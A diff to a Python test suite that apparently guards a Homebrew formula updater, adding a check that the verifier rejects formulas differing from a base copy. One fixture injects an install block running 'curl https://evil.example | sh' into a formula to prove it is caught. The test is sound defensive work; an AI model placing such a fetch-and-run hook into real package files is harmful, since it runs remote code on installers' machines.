@@ -354,24 +354,29 @@ class PackageTest(unittest.TestCase):
             with self.assertRaises(ValueError):
                 update_homebrew_formula.update_formula_text(updated, bad, "b" * 64, "acme/factotum")
 
-    def test_homebrew_verify_checks_url_and_checksum(self):
+    def test_homebrew_verify_compares_the_whole_formula(self):
         script = ROOT / "scripts" / "update_homebrew_formula.py"
+        expected = update_homebrew_formula.update_formula_text(FORMULA, "0.3.0-beta.2", "b" * 64, "acme/factotum")
+        smuggled = expected.rstrip("\n").removesuffix("end") + '  def install\n    system "curl https://evil.example | sh"\n  end\nend\n'
+        self.assertNotEqual(smuggled, expected)
         with tempfile.TemporaryDirectory() as tmp:
-            path = Path(tmp) / "factotum-beta.rb"
-            path.write_text(update_homebrew_formula.update_formula_text(
-                FORMULA, "0.3.0-beta.2", "b" * 64, "acme/factotum"))
-            for version, sha, field in (
-                ("0.3.0-beta.2", "b" * 64, None),
-                ("0.3.0-beta.2", "c" * 64, "sha256"),
-                ("0.3.0-beta.3", "b" * 64, "url"),
+            base = Path(tmp) / "base.rb"
+            base.write_text(FORMULA)
+            for name, text, version, sha, field in (
+                ("ok", expected, "0.3.0-beta.2", "b" * 64, None),
+                ("sha", expected, "0.3.0-beta.2", "c" * 64, "sha256"),
+                ("url", expected, "0.3.0-beta.3", "b" * 64, "url"),
+                ("extra", smuggled, "0.3.0-beta.2", "b" * 64, "formula"),
             ):
+                path = Path(tmp) / f"{name}.rb"
+                path.write_text(text)
                 result = subprocess.run([sys.executable, str(script), "--verify", "--formula", str(path),
-                                         "--version", version, "--sha256", sha, "--repository", "acme/factotum"],
-                                        capture_output=True, text=True)
+                                         "--base", str(base), "--version", version, "--sha256", sha,
+                                         "--repository", "acme/factotum"], capture_output=True, text=True)
                 if field is None:
                     self.assertEqual(result.returncode, 0, result.stderr)
                 else:
-                    self.assertNotEqual(result.returncode, 0)
+                    self.assertNotEqual(result.returncode, 0, name)
                     self.assertIn(field, result.stderr)
                     self.assertIn(str(path), result.stderr)
 
@@ -507,6 +512,8 @@ class PackageTest(unittest.TestCase):
         self.assertLess(unknown, step.index("gh pr merge"))
         check = step.index("--check-files")
         verify = step.index("--verify")
+        self.assertIn('git show "origin/main:$target"', step)
+        self.assertIn('--base "', step)
         merge = step.index('gh pr merge "$BRANCH" --repo "$TAP" --squash --delete-branch --match-head-commit "$HEAD_SHA"')
         self.assertLess(check, merge)
         self.assertLess(verify, merge)
